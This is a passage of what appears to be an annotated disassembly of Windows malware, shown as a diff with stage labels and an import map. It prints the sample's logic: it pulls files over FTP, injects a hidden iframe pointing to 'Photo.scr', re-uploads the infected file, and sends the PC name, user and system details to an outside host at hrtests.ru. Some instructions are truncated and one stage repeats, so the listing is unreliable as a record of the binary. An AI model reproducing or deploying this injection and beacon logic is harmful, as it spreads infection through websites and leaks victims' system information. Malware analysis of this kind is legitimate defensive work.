+  401682:	c7 85 48 bd ff ff 0f 	movl   $0xf,-0x42b8(%ebp)
+  401689:	00 00 00
+  40168c:	e8 7f 10 00 00       	call   0x402710   ; wininet!InternetCloseHandle
+  401691:	83 ec 04             	sub    $0x4,%esp
+  401694:	8b 85 30 bd ff ff    	mov    -0x42d0(%ebp),%eax
+  40169a:	89 04 24             	mov    %eax,(%esp)
+  40169d:	c7 85 48 bd ff ff 10 	movl   $0x10,-0x42b8(%ebp)
+  4016a4:	00 00 00
+  4016a7:	e8 64 10 00 00       	call   0x402710   ; wininet!InternetCloseHandle
+  4016ac:	83 ec 04             	sub    $0x4,%esp
+  4016af:	8b 85 2c bd ff ff    	mov    -0x42d4(%ebp),%eax
+  4016b5:	89 04 24             	mov    %eax,(%esp)
+  4016b8:	c7 85 48 bd ff ff 01 	movl   $0x1,-0x42b8(%ebp)
+  4016bf:	00 00 00
+  4016c2:	e8 49 10 00 00       	call   0x402710   ; wininet!InternetCloseHandle
+  4016c7:	83 ec 04             	sub    $0x4,%esp
+  4016ca:	31 c0                	xor    %eax,%eax
+  4016cc:	83 7d 18 01          	cmpl   $0x1,0x18(%ebp)
+  4016d0:	0f 94 c0             	sete   %al
+  4016d3:	89 85 40 bd ff ff    	mov    %eax,-0x42c0(%ebp)
+  4016d9:	8b 85 28 bd ff ff    	mov    -0x42d8(%ebp),%eax
+  4016df:	89 04 24             	mov    %eax,(%esp)
+  4016e2:	e8 39 bb 00 00       	call   0x40d220
+  4016e7:	8b 85 40 bd ff ff    	mov    -0x42c0(%ebp),%eax
+  4016ed:	8d 65 f4             	lea    -0xc(%ebp),%esp
+  4016f0:	5b                   	pop    %ebx
+  4016f1:	5e                   	pop    %esi
+  4016f2:	5f                   	pop    %edi
+  4016f3:	5d                   	pop    %ebp
+  4016f4:	c3                   	ret
+  4016f5:	8d 85 e8 bf ff ff    	lea    -0x4018(%ebp),%eax
+  4016fb:	c7 44 24 08 00 04 00 	movl   $0x400,0x8(%esp)
+  401702:	00
+  401703:	89 44 24 04          	mov    %eax,0x4(%esp)
+  401707:	c7 04 24 39 60 41 00 	movl   $0x416039,(%esp)   ; "%TEMP%"
+  40170e:	c7 85 48 bd ff ff 0a 	movl   $0xa,-0x42b8(%ebp)
+  401715:	00 00 00
+  401718:	e8 5b 0f 00 00       	call   0x402678   ; kernel32!ExpandEnvironmentStringsA
+  40171d:	83 ec 0c             	sub    $0xc,%esp
+  401720:	8d 85 d4 be ff ff    	lea    -0x412c(%ebp),%eax
+  401726:	89 44 24 0c          	mov    %eax,0xc(%esp)
+  40172a:	8d 85 e8 bf ff ff    	lea    -0x4018(%ebp),%eax
+  401730:	89 44 24 08          	mov    %eax,0x8(%esp)
+  401734:	8d 85 e8 df ff ff    	lea    -0x2018(%ebp),%eax
+  40173a:	c7 44 24 04 40 60 41 	movl   $0x416040,0x4(%esp)   ; "%s\%s"
+  401741:	00
+  401742:	89 04 24             	mov    %eax,(%esp)
+  401745:	e8 8e c7 00 00       	call   0x40ded8   ; msvcrt!sprintf
+  40174a:	8d 85 d4 be ff ff    	lea    -0x412c(%ebp),%eax
+  401750:	89 44 24 0c          	mov    %eax,0xc(%esp)
+  401754:	8b 45 14             	mov    0x14(%ebp),%eax
+  401757:	c7 44 24 04 2e 60 41 	movl   $0x41602e,0x4(%esp)   ; "%s/%s"
+  40175e:	00
+  40175f:	89 44 24 08          	mov    %eax,0x8(%esp)
+  401763:	8d 85 e8 ef ff ff    	lea    -0x1018(%ebp),%eax
+  401769:	89 04 24             	mov    %eax,(%esp)
+  40176c:	e8 67 c7 00 00       	call   0x40ded8   ; msvcrt!sprintf
+  401771:	8d 85 e8 df ff ff    	lea    -0x2018(%ebp),%eax
+  401777:	89 44 24 08          	mov    %eax,0x8(%esp)
+  40177b:	8d 85 e8 ef ff ff    	lea    -0x1018(%ebp),%eax
+  401781:	c7 44 24 18 00 00 00 	movl   $0x0,0x18(%esp)
+  401788:	00
+  401789:	c7 44 24 14 02 00 00 	movl   $0x2,0x14(%esp)
+  401790:	00
+  401791:	c7 44 24 10 00 00 00 	movl   $0x0,0x10(%esp)
+  401798:	00
+  401799:	c7 44 24 0c 00 00 00 	movl   $0x0,0xc(%esp)
+  4017a0:	00
+  4017a1:	89 44 24 04          	mov    %eax,0x4(%esp)
+  4017a5:	8b 85 30 bd ff ff    	mov    -0x42d0(%ebp),%eax
+  4017ab:	89 04 24             	mov    %eax,(%esp)
+  4017ae:	c7 85 48 bd ff ff 0b 	movl   $0xb,-0x42b8(%ebp)
+  4017b5:	00 00 00
+  4017b8:	e8 5b 0f 00 00       	call   0x402718   ; wininet!FtpGetFileA
+  4017bd:	83 ec 1c             	sub    $0x1c,%esp
+  4017c0:	8d 85 e8 df ff ff    	lea    -0x2018(%ebp),%eax
+  4017c6:	c7 44 24 04 46 60 41 	movl   $0x416046,0x4(%esp)   ; "r+"
+  4017cd:	00
+  4017ce:	89 04 24             	mov    %eax,(%esp)
+  4017d1:	e8 12 c7 00 00       	call   0x40dee8   ; msvcrt!fopen
+  4017d6:	85 c0                	test   %eax,%eax
+  4017d8:	89 85 3c bd ff ff    	mov    %eax,-0x42c4(%ebp)
+  4017de:	0f 84 de 00 00 00    	je     0x4018c2
+  4017e4:	c7 85 40 bd ff ff 00 	movl   $0x0,-0x42c0(%ebp)
+  4017eb:	00 00 00
+  4017ee:	eb 2a                	jmp    0x40181a
+  4017f0:	8d 85 c1 bd ff ff    	lea    -0x423f(%ebp),%eax
+  4017f6:	c7 44 24 04 24 60 41 	movl   $0x416024,0x4(%esp)   ; "Photo.scr"
+  4017fd:	00
+  4017fe:	89 04 24             	mov    %eax,(%esp)
+  401801:	e8 da c6 00 00       	call   0x40dee0   ; msvcrt!strstr
+  401806:	85 c0                	test   %eax,%eax
+  401808:	b8 01 00 00 00       	mov    $0x1,%eax
+  40180d:	0f 44 85 40 bd ff ff 	cmove  -0x42c0(%ebp),%eax
+  401814:	89 85 40 bd ff ff    	mov    %eax,-0x42c0(%ebp)
+  40181a:	8d 85 c1 bd ff ff    	lea    -0x423f(%ebp),%eax
+  401820:	89 44 24 08          	mov    %eax,0x8(%esp)
+  401824:	c7 44 24 04 49 60 41 	movl   $0x416049,0x4(%esp)   ; "%80s"
+  40182b:	00
+  40182c:	8b 85 3c bd ff ff    	mov    -0x42c4(%ebp),%eax
+  401832:	89 04 24             	mov    %eax,(%esp)
+  401835:	e8 b6 c6 00 00       	call   0x40def0   ; msvcrt!fscanf
+  40183a:	83 f8 01             	cmp    $0x1,%eax
+  40183d:	74 b1                	je     0x4017f0
+  40183f:	83 bd 40 bd ff ff 01 	cmpl   $0x1,-0x42c0(%ebp)
+  401846:	74 26                	je     0x40186e
+  401848:	8b 85 3c bd ff ff    	mov    -0x42c4(%ebp),%eax
+  40184e:	c7 44 24 08 41 00 00 	movl   $0x41,0x8(%esp)
+  401855:	00
+  401856:	c7 44 24 04 01 00 00 	movl   $0x1,0x4(%esp)
+  40185d:	00
+  40185e:	c7 04 24 50 60 41 00 	movl   $0x416050,(%esp)   ; "
+<iframe src=Photo.scr width=1 height=1 frameborder=0>
+</iframe>
+"
+  401865:	89 44 24 0c          	mov    %eax,0xc(%esp)
+  401869:	e8 8a c6 00 00       	call   0x40def8   ; msvcrt!fwrite
+  40186e:	8b 85 3c bd ff ff    	mov    -0x42c4(%ebp),%eax
+  401874:	89 04 24             	mov    %eax,(%esp)
+  401877:	e8 84 c6 00 00       	call   0x40df00   ; msvcrt!fclose
+  40187c:	8d 85 e8 ef ff ff    	lea    -0x1018(%ebp),%eax
+  401882:	89 44 24 08          	mov    %eax,0x8(%esp)
+  401886:	8d 85 e8 df ff ff    	lea    -0x2018(%ebp),%eax
+  40188c:	c7 44 24 10 00 00 00 	movl   $0x0,0x10(%esp)
+  401893:	00
+  401894:	c7 44 24 0c 02 00 00 	movl   $0x2,0xc(%esp)
+  40189b:	00
+  40189c:	89 44 24 04          	mov    %eax,0x4(%esp)
+  4018a0:	8b 85 30 bd ff ff    	mov    -0x42d0(%ebp),%eax
+  4018a6:	89 04 24             	mov    %eax,(%esp)
+  4018a9:	c7 85 48 bd ff ff 0c 	movl   $0xc,-0x42b8(%ebp)
+  4018b0:	00 00 00
+  4018b3:	e8 48 0e 00 00       	call   0x402700   ; wininet!FtpPutFileA
+  4018b8:	8b 45 18             	mov    0x18(%ebp),%eax
+  4018bb:	83 ec 14             	sub    $0x14,%esp
+  4018be:	85 c0                	test   %eax,%eax
+  4018c0:	74 43                	je     0x401905
+  4018c2:	8d 85 e8 df ff ff    	lea    -0x2018(%ebp),%eax
+  4018c8:	89 04 24             	mov    %eax,(%esp)
+  4018cb:	c7 85 48 bd ff ff 0d 	movl   $0xd,-0x42b8(%ebp)
+  4018d2:	00 00 00
+  4018d5:	e8 a6 0d 00 00       	call   0x402680   ; kernel32!DeleteFileA
+  4018da:	83 ec 04             	sub    $0x4,%esp
+  4018dd:	e9 61 fd ff ff       	jmp    0x401643
+  4018e2:	0f b7 05 00 50 41 00 	movzwl 0x415000,%eax
+  4018e9:	8d bd 14 be ff ff    	lea    -0x41ec(%ebp),%edi
+  4018ef:	be 02 50 41 00       	mov    $0x415002,%esi   ; "hp"
+  4018f4:	66 89 85 12 be ff ff 	mov    %ax,-0x41ee(%ebp)
+  4018fb:	b8 94 00 00 00       	mov    $0x94,%eax
+  401900:	e9 c9 fc ff ff       	jmp    0x4015ce
+  401905:	8d 85 e8 c7 ff ff    	lea    -0x3818(%ebp),%eax
+  40190b:	c7 44 24 10 00 00 00 	movl   $0x0,0x10(%esp)
+  401912:	00
+  401913:	c7 44 24 0c 02 00 00 	movl   $0x2,0xc(%esp)
+  40191a:	00
+  40191b:	c7 44 24 08 00 00 00 	movl   $0x80000000,0x8(%esp)
+  401922:	80
+  401923:	89 44 24 04          	mov    %eax,0x4(%esp)
+  401927:	8b 85 30 bd ff ff    	mov    -0x42d0(%ebp),%eax
+  40192d:	89 04 24             	mov    %eax,(%esp)
+  401930:	c7 85 48 bd ff ff 11 	movl   $0x11,-0x42b8(%ebp)
+  401937:	00 00 00
+  40193a:	e8 e1 0d 00 00       	call   0x402720   ; wininet!FtpOpenFileA
+  40193f:	83 ec 14             	sub    $0x14,%esp
+  401942:	85 c0                	test   %eax,%eax
+  401944:	0f 84 78 ff ff ff    	je     0x4018c2
+  40194a:	8d 85 e8 c3 ff ff    	lea    -0x3c18(%ebp),%eax
+  401950:	c7 44 24 08 00 04 00 	movl   $0x400,0x8(%esp)
+  401957:	00
+  401958:	89 44 24 04          	mov    %eax,0x4(%esp)
+  40195c:	c7 04 24 dd 60 41 00 	movl   $0x4160dd,(%esp)   ; "%APPDATA%"
+  401963:	c7 85 48 bd ff ff 13 	movl   $0x13,-0x42b8(%ebp)
+  40196a:	00 00 00
+  40196d:	e8 06 0d 00 00       	call   0x402678   ; kernel32!ExpandEnvironmentStringsA
+  401972:	8b 45 08             	mov    0x8(%ebp),%eax
+  401975:	83 ec 0c             	sub    $0xc,%esp
+  401978:	89 44 24 04          	mov    %eax,0x4(%esp)
+  40197c:	8d 85 81 bd ff ff    	lea    -0x427f(%ebp),%eax
+  401982:	89 04 24             	mov    %eax,(%esp)
+  401985:	e8 8e c5 00 00       	call   0x40df18   ; msvcrt!strcpy
+  40198a:	0f b6 85 86 bd ff ff 	movzbl -0x427a(%ebp),%eax
+  401991:	88 85 81 bd ff ff    	mov    %al,-0x427f(%ebp)
+  401997:	8d 85 d4 be ff ff    	lea    -0x412c(%ebp),%eax
+  40199d:	89 44 24 1c          	mov    %eax,0x1c(%esp)
+  4019a1:	8b 45 14             	mov    0x14(%ebp),%eax
+  4019a4:	89 44 24 18          	mov    %eax,0x18(%esp)
+  4019a8:	8d 85 e8 c3 ff ff    	lea    -0x3c18(%ebp),%eax
+  4019ae:	89 44 24 14          	mov    %eax,0x14(%esp)
+  4019b2:	8b 45 10             	mov    0x10(%ebp),%eax
+  4019b5:	89 44 24 10          	mov    %eax,0x10(%esp)
+  4019b9:	8b 45 0c             	mov    0xc(%ebp),%eax
+  4019bc:	c7 44 24 04 94 60 41 	movl   $0x416094,0x4(%esp)   ; "http://hrtests.ru/S.php?ver=24&pc=%s&user=%s&sys=%s&cmd=%s&startup=%s/%s"
+  4019c3:	00
+  4019c4:	89 44 24 0c          	mov    %eax,0xc(%esp)
+  4019c8:	8d 85 81 bd ff ff    	lea    -0x427f(%ebp),%eax
+  4019ce:	89 44 24 08          	mov    %eax,0x8(%esp)
+  4019d2:	8d 85 e8 d7 ff ff    	lea    -0x2818(%ebp),%eax
+  4019d8:	89 04 24             	mov    %eax,(%esp)
+  4019db:	e8 f8 c4 00 00       	call   0x40ded8   ; msvcrt!sprintf
+  4019e0:	8d 85 e8 d7 ff ff    	lea    -0x2818(%ebp),%eax
+  4019e6:	c7 44 24 14 00 00 00 	movl   $0x0,0x14(%esp)
+  4019ed:	00
+  4019ee:	c7 44 24 10 00 00 00 	movl   $0x0,0x10(%esp)
+  4019f5:	00
+  4019f6:	c7 44 24 0c 00 00 00 	movl   $0x0,0xc(%esp)
+  4019fd:	00
+  4019fe:	c7 44 24 08 00 00 00 	movl   $0x0,0x8(%esp)
+  401a05:	00
+  401a06:	89 44 24 04          	mov    %eax,0x4(%esp)
+  401a0a:	8b 85 2c bd ff ff    	mov    -0x42d4(%ebp),%eax
+  401a10:	89 04 24             	mov    %eax,(%esp)
+  401a13:	c7 85 48 bd ff ff 12 	movl   $0x12,-0x42b8(%ebp)
+  401a1a:	00 00 00
+  401a1d:	e8 06 0d 00 00       	call   0x402728   ; wininet!InternetOpenUrlA
+  401a22:	83 ec 18             	sub    $0x18,%esp
+  401a25:	85 c0                	test   %eax,%eax
+  401a27:	74 15                	je     0x401a3e
+  401a29:	89 04 24             	mov    %eax,(%esp)
+  401a2c:	c7 85 48 bd ff ff 02 	movl   $0x2,-0x42b8(%ebp)
+  401a33:	00 00 00
+  401a36:	e8 d5 0c 00 00       	call   0x402710   ; wininet!InternetCloseHandle
+  401a3b:	83 ec 04             	sub    $0x4,%esp
+  401a3e:	c7 45 18 01 00 00 00 	movl   $0x1,0x18(%ebp)
+  401a45:	e9 78 fe ff ff       	jmp    0x4018c2
+  401a4a:	31 c0                	xor    %eax,%eax
+  401a4c:	b9 ff 01 00 00       	mov    $0x1ff,%ecx
+  401a51:	8d bd ec ef ff ff    	lea    -0x1014(%ebp),%edi
+  401a57:	f3 ab                	rep stos %eax,%es:(%edi)
+  401a59:	8d 85 d4 be ff ff    	lea    -0x412c(%ebp),%eax
+  401a5f:	c7 85 e8 ef ff ff 00 	movl   $0x0,-0x1018(%ebp)
+  401a66:	00 00 00
+  401a69:	89 44 24 0c          	mov    %eax,0xc(%esp)
+  401a6d:	8b 45 14             	mov    0x14(%ebp),%eax
+  401a70:	c7 44 24 04 2e 60 41 	movl   $0x41602e,0x4(%esp)   ; "%s/%s"
+  401a77:	00
+  401a78:	89 44 24 08          	mov    %eax,0x8(%esp)
+  401a7c:	8d 85 e8 ef ff ff    	lea    -0x1018(%ebp),%eax
+  401a82:	89 04 24             	mov    %eax,(%esp)
+  401a85:	e8 4e c4 00 00       	call   0x40ded8   ; msvcrt!sprintf
+  401a8a:	8b 45 18             	mov    0x18(%ebp),%eax
+  401a8d:	89 44 24 10          	mov    %eax,0x10(%esp)
+  401a91:	8d 85 e8 ef ff ff    	lea    -0x1018(%ebp),%eax
+  401a97:	89 44 24 0c          	mov    %eax,0xc(%esp)
+  401a9b:	8b 45 10             	mov    0x10(%ebp),%eax
+  401a9e:	89 44 24 08          	mov    %eax,0x8(%esp)
+  401aa2:	8b 45 0c             	mov    0xc(%ebp),%eax
+  401aa5:	89 44 24 04          	mov    %eax,0x4(%esp)
+  401aa9:	8b 45 08             	mov    0x8(%ebp),%eax
+  401aac:	89 04 24             	mov    %eax,(%esp)
+  401aaf:	c7 85 48 bd ff ff 09 	movl   $0x9,-0x42b8(%ebp)
+  401ab6:	00 00 00
+  401ab9:	e8 82 f8 ff ff       	call   0x401340
+  401abe:	83 f8 01             	cmp    $0x1,%eax
+  401ac1:	b8 01 00 00 00       	mov    $0x1,%eax
+  401ac6:	0f 45 45 18          	cmovne 0x18(%ebp),%eax
+  401aca:	89 45 18             	mov    %eax,0x18(%ebp)
+  401acd:	e9 de fa ff ff       	jmp    0x4015b0
+  401ad2:	83 c5 18             	add    $0x18,%ebp
+  401ad5:	83 bd 48 bd ff ff 12 	cmpl   $0x12,-0x42b8(%ebp)
+  401adc:	8b 85        	mov    -0x42b4(%ebp),%eax
+
+##############################################################################
+## STAGE 10 - telemetry beacon (S.php)   [0x401905 - 0x401960]
+##############################################################################
+00401905 <.data+0x905>:
+  401905:	8d 85 e8 c7 ff ff    	lea    -0x3818(%ebp),%eax
+  40190b:	c7 44 24 10 00 00 00 	movl   $0x0,0x10(%esp)
+  401912:	00
+  401913:	c7 44 24 0c 02 00 00 	movl   $0x2,0xc(%esp)
+  40191a:	00
+  40191b:	c7 44 24 08 00 00 00 	movl   $0x80000000,0x8(%esp)
+  401922:	80
+  401923:	89 44 24 04          	mov    %eax,0x4(%esp)
+  401927:	8b 85 30 bd ff ff    	mov    -0x42d0(%ebp),%eax
+  40192d:	89 04 24             	mov    %eax,(%esp)
+  401930:	c7 85 48 bd ff ff 11 	movl   $0x11,-0x42b8(%ebp)
+  401937:	00 00 00
+  40193a:	e8 e1 0d 00 00       	call   0x402720   ; wininet!FtpOpenFileA
+  40193f:	83 ec 14             	sub    $0x14,%esp
+  401942:	85 c0                	test   %eax,%eax
+  401944:	0f 84 78 ff ff ff    	je     0x4018c2
+  40194a:	8d 85 e8 c3 ff ff    	lea    -0x3c18(%ebp),%eax
+  401950:	c7 44 24 08 00 04 00 	movl   $0x400,0x8(%esp)
+  401957:	00
+  401958:	89 44 24 04          	mov    %eax,0x4(%esp)
+  40195c:	c7 04 24 dd    	movl   $0x4160dd,(%esp)   ; "%APPDATA%"
+
+##############################################################################
+## IAT / thunk map (calls resolved above)
+##############################################################################
+  0x402650  kernel32!SetUnhandledExceptionFilter
+  0x402658  kernel32!ExitProcess
+  0x402660  kernel32!GetModuleHandleA
+  0x402668  kernel32!GetProcAddress
+  0x402670  kernel32!GetModuleFileNameA
+  0x402678  kernel32!ExpandEnvironmentStringsA
+  0x402680  kernel32!DeleteFileA
+  0x402688  kernel32!QueryPerformanceFrequency
+  0x402690  kernel32!QueryPerformanceCounter
+  0x402698  kernel32!GetTickCount
+  0x4026a0  kernel32!Sleep
+  0x4026a8  kernel32!FindResourceA
+  0x4026b0  kernel32!LoadResource
+  0x4026b8  kernel32!LockResource
+  0x4026c0  kernel32!SizeofResource
+  0x4026c8  kernel32!CreateFileA
+  0x4026d0  kernel32!WriteFile
+  0x4026d8  kernel32!CloseHandle
+  0x4026e0  wininet!InternetOpenA
+  0x4026e8  wininet!InternetSetOptionA
+  0x4026f0  wininet!InternetConnectA
+  0x4026f8  wininet!FtpFindFirstFileA
+  0x402700  wininet!FtpPutFileA
+  0x402708  wininet!InternetFindNextFileA
+  0x402710  wininet!InternetCloseHandle
+  0x402718  wininet!FtpGetFileA
+  0x402720  wininet!FtpOpenFileA
+  0x402728  wininet!InternetOpenUrlA
+  0x402730  wininet!InternetReadFile
+  0x40dea0  msvcrt!_write
+  0x40dea8  msvcrt!__getmainargs
+  0x40deb0  msvcrt!_setmode
+  0x40deb8  msvcrt!__p__fmode
+  0x40dec0  msvcrt!__p__environ
+  0x40dec8  msvcrt!_cexit
+  0x40ded0  msvcrt!signal
+  0x40ded8  msvcrt!sprintf
+  0x40dee0  msvcrt!strstr
+  0x40dee8  msvcrt!fopen
+  0x40def0  msvcrt!fscanf
+  0x40def8  msvcrt!fwrite
+  0x40df00  msvcrt!fclose
+  0x40df08  msvcrt!srand
+  0x40df10  msvcrt!rand
+  0x40df18  msvcrt!strcpy
+  0x40df20  msvcrt!_endthread
+  0x40df28  msvcrt!memset
+  0x40df30  msvcrt!strlen
+  0x40df38  msvcrt!strncpy
+  0x40df40  msvcrt!_beginthread
+  0x40df48  msvcrt!abort
+  0x40df50  msvcrt!free
+  0x40df58  msvcrt!malloc
+  0x40df60  msvcrt!strcmp
+  0x40df68  msvcrt!fputs
+  0x40df70  msvcrt!fputc
+  0x40df78  msvcrt!memcmp
+  0x40df80  msvcrt!memcpy
+  0x40df88  msvcrt!realloc
+  0x40df90  msvcrt!vfprintf
+  0x40df98  msvcrt!calloc
+  0x414300  shell32!ShellExecuteA
+  0x414308  kernel32!VirtualQuery
+  0x414310  kernel32!VirtualProtect
+  0x414318  kernel32!GetCommandLineA
+  0x414320  kernel32!GetStartupInfoA
+  0x414328  kernel32!EnterCriticalSection
+  0x414330  kernel32!TlsGetValue
+  0x414338  kernel32!GetLastError
+  0x414340  kernel32!LeaveCriticalSection
+  0x414348  kernel32!DeleteCriticalSection
+  0x414350  kernel32!InitializeCriticalSection
+  0x414358  kernel32!GetAtomNameA
+  0x414360  kernel32!CreateMutexA
+  0x414368  kernel32!WaitForSingleObject
+  0x414370  kernel32!FindAtomA
+  0x414378  kernel32!AddAtomA
+  0x414380  kernel32!ReleaseMutex
+  0x414388  kernel32!TlsAlloc
+  0x414390  kernel32!GetCurrentThreadId
+  0x414398  kernel32!CreateEventA
+  0x4143a0  kernel32!GetCurrentProcess
+  0x4143a8  kernel32!GetCurrentThread
+  0x4143b0  kernel32!DuplicateHandle
+  0x4143b8  kernel32!GetThreadPriority
+  0x4143c0  kernel32!TlsSetValue
+  0x4143c8  kernel32!GetProcessAffinityMask
+  0x4143d0  kernel32!SetProcessAffinityMask
+  0x4143d8  kernel32!SetLastError
+  0x4143e0  kernel32!InterlockedIncrement
+  0x4143e8  kernel32!InterlockedDecrement
+  0x4143f0  kernel32!ResetEvent
+  0x4143f8  kernel32!GetHandleInformation
+  0x414400  kernel32!SetEvent
+  0x414408  kernel32!SuspendThread
+  0x414410  kernel32!GetThreadContext
+  0x414418  kernel32!SetThreadContext
+  0x414420  kernel32!ResumeThread
+  0x414428  kernel32!SetThreadPriority
+  0x414430  kernel32!ReleaseSemaphore
+  0x414438  kernel32!CreateSemaphoreA
+  0x414440  kernel32!InterlockedExchangeAdd
+  0x414448  kernel32!WaitForMultipleObjects
+  0x414450  kernel32!TryEnterCriticalSection
+  0x414458  msvcrt!memmove
+  0x414460  msvcrt!printf
+  0x414468  msvcrt!fprintf
+  0x414470  msvcrt!_setjmp
+  0x414478  msvcrt!_endthreadex
+  0x414480  msvcrt!longjmp
+  0x414488  msvcrt!_beginthreadex
+  0x414490  msvcrt!exit
+  0x414498  msvcrt!_ftime
